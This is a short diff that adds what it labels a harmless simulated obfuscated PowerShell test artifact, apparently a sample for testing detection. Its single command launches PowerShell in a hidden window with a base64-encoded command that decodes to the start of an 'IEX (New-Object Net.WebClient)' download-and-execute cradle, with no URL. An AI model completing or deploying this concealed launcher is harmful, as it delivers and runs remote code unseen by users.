@@ -1,0 +1,2 @@
+# Harmless simulated obfuscated PowerShell test artifact
+powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA
